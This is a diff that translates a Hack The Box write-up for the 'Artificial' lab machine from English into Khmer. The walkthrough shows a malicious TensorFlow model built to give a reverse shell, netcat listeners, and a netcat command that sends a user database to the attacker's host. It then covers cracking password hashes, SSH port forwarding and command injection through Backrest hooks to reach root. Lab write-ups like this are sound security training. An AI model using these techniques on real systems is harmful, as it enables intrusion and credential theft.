@@ -2,8 +2,9 @@
 title: "HTB: Artificial"
 date: 2025-07-06
 author: YUN Mony
+lang: km
 categories: [Hackthebox]
-description: "Artificial Machine is a retired machine, and its difficulty is easy"
+description: "Artificial ជា Linux machine កម្រិត Easy របស់ HTB។"
 tags:
   - HTB
   - Hackthebox
@@ -13,10 +14,10 @@ image:
   alt: "HTB : Artificial"
 ---
 
-So Artificial is an easy Linux Machine that what we want to solve this time. It took me 2 days to complete this box.
-Lets start hacking!
-## Reconnaissance 
-- Start with the nmap scan with the given IP to find out open ports.
+Artificial ជា Linux machine កម្រិត Easy ដែលខ្ញុំចំណាយពេលពីរថ្ងៃទើបដោះស្រាយបាន។
+តោះចាប់ផ្ដើម!
+## ពិនិត្យដំបូង
+- ខ្ញុំចាប់ផ្ដើមដោយ scan IP ដែលផ្ដល់ឱ្យ ដើម្បីរក port បើក។
 ```bash
 nmap -sV -vv 10.10.xx.xx -oA /Artificial/nmap
  # Nmap 7.97 scan initiated Sat Jul  5 16:06:41 2025 as: nmap -sV -vv -oA nmap 10.10.11.74
@@ -33,13 +34,13 @@ nmap -sV -vv 10.10.xx.xx -oA /Artificial/nmap
   12   │ Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
   13   │ # Nmap done at Sat Jul  5 16:06:48 2025 -- 1 IP address (1 host up) scanned in 7.14 seconds
 ```
-- The result, show that only port 22 and port 80 are opened.
-- First, add target's IP address `10.10.xx.xx` to /etc/hosts.
-`sudo echo '10.10.xx.xx artificial.htb' >> /etc/hosts` 
-## Enumeration
-- Start navigating the website, to see what is the website is about.
+- លទ្ធផលបង្ហាញថាមានតែ port 22 និង 80 បើក។
+- ខ្ញុំបន្ថែម IP របស់ target `10.10.xx.xx` ទៅ `/etc/hosts`។
+`echo '10.10.xx.xx artificial.htb' | sudo tee -a /etc/hosts`
+## ស្វែងរកព័ត៌មាន
+- ខ្ញុំបើកមើលគេហទំព័រថាវាធ្វើអ្វី។
 ![alt text](/assets/img/images/artificial1.png)
-- It looks like something related, to Machine Learning. i manually explored the website, and come across a python code related to machine learning training model. This is a sample not meaningful of real machine learning. It is a hint for us.
+- វាមើលទៅពាក់ព័ន្ធនឹង Machine Learning។ ខ្ញុំសាកប្រើគេហទំព័រ ហើយឃើញ Python code សម្រាប់ train model។ Code គំរូនេះជាតម្រុយមួយ។
 ```python
 import numpy as np
 import pandas as pd
@@ -78,10 +79,10 @@ model.fit(X, y, epochs=100, verbose=1)
 # Save the model
 model.save('profits_model.h5')
 ```
-- So i registered an account to log in.
+- ខ្ញុំចុះឈ្មោះ account ដើម្បី login។
 ![alt text](/assets/img/images/artificial2.png)
-- We can upload a model. What i'm thinking here if we can upload an malicious model. So i googled about RCE with tensorflow. I used Deepseek LLM to generate a python code to generate a exploit.h5 in order to get reverse shell on the server. 
-### Tensorflow RCE
+- គេហទំព័រអនុញ្ញាតឱ្យ upload model។ ខ្ញុំសួរខ្លួនឯងថា តើអាច upload model ដែលមាន payload បានទេ? ខ្ញុំស្វែងរកពី TensorFlow RCE ហើយប្រើ DeepSeek ជួយសរសេរ Python code បង្កើត `exploit.h5` សម្រាប់ reverse shell។
+### TensorFlow RCE
 ```python
 import tensorflow as tf
 import os
@@ -97,91 +98,91 @@ model.add(tf.keras.layers.Lambda(exploit))
 model.compile()
 model.save("exploit.h5")
 ```
-- The code above is used to generate a malicious model called exploit.h5. Don't forget to modify your host IP, and port.
-- I used uv with Cpython 3.8 venv to install tensorflow and run the code to generate `exploit.h5`. 
-## Exploitation
+- Code ខាងលើបង្កើត model `exploit.h5`។ ត្រូវប្ដូរ IP និង port ទៅតាមម៉ាស៊ីនរបស់អ្នក។
+- ខ្ញុំប្រើ `uv` និង CPython 3.8 virtual environment ដើម្បីដំឡើង TensorFlow ហើយដំណើរការ code នោះ។
+## វាយប្រហារ
 ### Reverse Shell
-- Then go back to the website, and uploading our malicious model `exploit.h5`, 
+- ខ្ញុំត្រឡប់ទៅគេហទំព័រ ហើយ upload `exploit.h5`។
 ![alt text](/assets/img/images/artificial3.png)
-- As you can see, we are able to successfully upload our malicious model. So next is setup the listener on our host.
+- Upload បានជោគជ័យ។ បន្ទាប់មក ខ្ញុំបើក listener នៅលើម៉ាស៊ីនខ្លួនឯង។
 ```
 ncat -lvnp 4444
 ```
-- Then click on View Predictions on the website.
+- ខ្ញុំចុច `View Predictions` លើគេហទំព័រ។
 ![alt text](/assets/img/images/artificial4.png)
-- Gyah, we got in the web server. 
-- After we got in the server what i will do first is to see what is our current user. So we are app user.
-- View /etc/passwd file if there is any other users.
+- បាន shell ចូល web server ហើយ!
+- ខ្ញុំពិនិត្យថា shell នេះដំណើរការជា user អ្វី។ លទ្ធផលគឺ `app`។
+- ខ្ញុំមើល `/etc/passwd` ដើម្បីរក user ផ្សេងទៀត។
 ![alt text](/assets/img/images/artificial5.png)
 ### Linpeas
-- Beside user app there is another username "gael". We need to move to gael in order to get the user flag. So i tried to run linpeas to find interesting files or misconfiguration.
+- ក្រៅពី `app` មាន user `gael`។ ខ្ញុំត្រូវចូលជា `gael` ដើម្បីយក user flag។ ខ្ញុំសាកដំណើរការ `linpeas` រក file ឬ configuration ដែលគួរឱ្យចាប់អារម្មណ៍។
 ![alt text](/assets/img/images/artificial6.png)
-- I'm hosting a simple HTTP server on our host to transfer the linpeas.sh to the target machine. and start execute linpeas.
-- On target machine:
+- ខ្ញុំបើក HTTP server សាមញ្ញនៅម៉ាស៊ីនខ្លួនឯង ដើម្បីផ្ទេរ `linpeas.sh` ទៅ target ហើយដំណើរការវា។
+- នៅលើ target៖
 ```bash
 chmod +x linpeas.sh # add execute permission to linpeas.sh
 ./linpeas.sh # execute the script
 ```
-- The result of Linpeas doesn't have any misconfiguration, instead i found a sqlite file called users.db in the instance directory under app directory which is the website itself. 
+- `linpeas` មិនបង្ហាញ misconfiguration ច្បាស់ៗទេ។ ប៉ុន្តែខ្ញុំរកឃើញ SQLite database `users.db` ក្នុង directory `instance` របស់ app។
 ![alt text](/assets/img/images/artificial7.png)
-- Lets transfer it from target machine to our host. I used netcat again for the transferring.
-- On our machine:
+- ខ្ញុំផ្ទេរ database នេះពី target មកម៉ាស៊ីនខ្លួនឯងដោយប្រើ `netcat`។
+- នៅលើម៉ាស៊ីនខ្ញុំ៖
 ```bash
 ncat -lvnp 4445 > users.db
 ```
-- On target machine:
-- make sure you are in /instance directory.
+- នៅលើ target៖
+- ត្រូវប្រាកដថាកំពុងស្ថិតក្នុង directory `instance`។
 ```bash
 nc 10.10.xx.xx 4445 < users.db
 ```
 ![alt text](/assets/img/images/artificial8.png)
-- Once we execute it on target machine, it appears like this you can Control+C to cancel and you will see users.db on your host.
+- ពេល command ដំណើរការ វានឹងមើលទៅដូចក្នុងរូប។ ចុច `Ctrl+C` ដើម្បីបញ្ចប់ ហើយពិនិត្យ `users.db` នៅលើម៉ាស៊ីនខ្លួនឯង។
 ![alt text](/assets/img/images/artificial9.png)
-- We found password hash of user gael which is existed on the target machine. and i know it is a MD5 hash, since i view the source code of app.py.
-- Now lets copy and crack the MD5 hash.
-- I used hashcat to crack with rockyou.txt wordlist. and we get gael's password. Now lets SSH to the target as gael since we know that the server also has port 22 opened.
+- ខ្ញុំរកឃើញ password hash របស់ `gael`។ ខ្ញុំដឹងថាវាជា MD5 ព្រោះបានអាន source code ក្នុង `app.py`។
+- ខ្ញុំចម្លង hash ទៅ file ហើយចាប់ផ្ដើម crack។
+- ខ្ញុំប្រើ `hashcat` ជាមួយ wordlist `rockyou.txt` ហើយរកបាន password របស់ `gael`។ ព្រោះ port 22 បើក ខ្ញុំសាក SSH ជា user នេះ។
 ```bash
 ssh gael@10.10.xx.xx 
 ```
 ![alt text](/assets/img/images/artificial10.png)
-- We got user flag. Now lets move on to find a way to root user.
-## Privilege Escalation
-- First try `sudo -l` to see if gael has any sudo privilege to run any tools. Sadly, gael is not in sudoers. 
-- Second option which is run linpeas again. Linpeas is so powerful. It does everything to find out the flaws in the system for you, when you can sit and drink matcha waiting for the results.
+- ខ្ញុំទទួលបាន user flag។ បន្ទាប់មក ខ្ញុំរកផ្លូវទៅ `root`។
+## បង្កើនសិទ្ធិ
+- ខ្ញុំសាក `sudo -l` មុន ដើម្បីមើលសិទ្ធិរបស់ `gael`។ គាត់មិននៅក្នុង sudoers ទេ។
+- ខ្ញុំដំណើរការ `linpeas` ម្ដងទៀត ដើម្បីពិនិត្យប្រព័ន្ធឱ្យបានលម្អិត។
 ### Linpeas
-- The result displayed, i look carefully, and saw something interesting backup tar archive in /var/backup. And an interesting port 9898 hosting a service.
+- ខ្ញុំឃើញ backup archive ក្នុង `/var/backup` និង service មួយនៅ port 9898។
 ![alt text](/assets/img/images/artificial11.png)
-- It seems like sysadm group can read this tar archive, so i check gael's group. 
+- Archive នោះអាចអានបានដោយ group `sysadm`។ ខ្ញុំពិនិត្យ group របស់ `gael`។
 ![alt text](/assets/img/images/artificial12.png)
-- gael also in group sysadmin, so we can read this archive. extract this archive and output it on gael home directory.
+- `gael` នៅក្នុង group នេះ ដូច្នេះខ្ញុំអាចពន្លា archive ទៅ home directory របស់គាត់។
 ```bash
 tar -xf backrest_backup.tar.gz -C ~/
 ```
-- Backrest is a web UI and orchestrator for restic backup. 
-- There is a hidden dir called .config that contains a config.json file that store username and bcrypt password hash that encoded with Base64.
+- Backrest ជា web UI សម្រាប់គ្រប់គ្រង backup ដោយប្រើ restic។
+- ក្នុង hidden directory `.config` មាន `config.json` ដែលផ្ទុក username និង bcrypt password hash ដែល encode ជា Base64។
 ![alt text](/assets/img/images/artificial13.png)
-- Decode the hash and echo it into a file on our host.
+- ខ្ញុំ decode hash ហើយរក្សាទុកវាក្នុង file នៅលើម៉ាស៊ីនខ្លួនឯង។
 ![alt text](/assets/img/images/artificial14.png)
-- Crack it with hashcat or john. I prefer hashcat with GPU acceleration.
+- ខ្ញុំ crack ដោយ `hashcat` ឬ `john`។ ខ្ញុំជ្រើស `hashcat` ព្រោះអាចប្រើ GPU។
 ![alt text](/assets/img/images/artificial15.png)
-- We successfully cracked the hash.
+- ខ្ញុំ crack hash បានជោគជ័យ។
 ### Port Forwarding
-- Since we know that a service running on port 9898. Lets do port forwarding to allow our host to visit target's server on port 9898.
-- Use the following command on our host:
+- ព្រោះ Backrest ដំណើរការនៅ port 9898 ខ្ញុំធ្វើ port forwarding ដើម្បីចូលពីម៉ាស៊ីនខ្លួនឯង។
+- ដំណើរការ command ខាងក្រោមនៅលើម៉ាស៊ីនខ្ញុំ៖
 ```bash
 ssh -N -L 9898:localhost:9898 gael@10.10.xx.xx
 
 ## Enter the password of gael
 ```
-- Now visit http://localhost:9898 on our host machine. We will see a login form of backrest UI.
-- Use the username from config.json of backrest and a password we just cracked.
+- ខ្ញុំបើក `http://localhost:9898` ហើយឃើញទំព័រ login របស់ Backrest។
+- ខ្ញុំប្រើ username ពី `config.json` និង password ដែលទើប crack បាន។
 ### Command Injection
-- After reading docs, and with the help of LLM, we can do command injection to get reverse shell or read the content of root.txt directly with hook that run script with the same permission as backup service (this means root).
+- ក្រោយអាន documentation និងប្រើ LLM ជួយស្រាវជ្រាវ ខ្ញុំឃើញថា hook អាចដំណើរការ script ជាមួយសិទ្ធិរបស់ backup service ដែលជា `root`។ ដូច្នេះខ្ញុំអាចប្រើ command injection ដើម្បីទទួល reverse shell ឬអាន `/root/root.txt` ផ្ទាល់។
 ![alt text](/assets/img/images/artificial16.png)
-- That is where we inject our command. Don't forget to generate the password and Submit.
+- ខ្ញុំដាក់ command នៅទីនេះ។ កុំភ្លេចបង្កើត password ហើយចុច `Submit`។
 ![alt text](/assets/img/images/artificial17.png)
-- Go to our repo we just created. then click on "Prune now"
+- ខ្ញុំចូល repo ដែលទើបបង្កើត ហើយចុច `Prune now`។
 ![alt text](/assets/img/images/artificial18.png)
-- Bomb we get root flag. now submit the answer and we Artificial has been pwned!
+- បាន root flag ហើយ! ខ្ញុំយកវាទៅ submit ហើយបញ្ចប់ Artificial។
 ![alt text](/assets/img/images/artificial19.png)
-- Thanks guys, for reading my writeup!, my English grammar is broken, So, don't mind my knowledge and grammar mistakes.
+- អរគុណដែលអាន writeup របស់ខ្ញុំ។
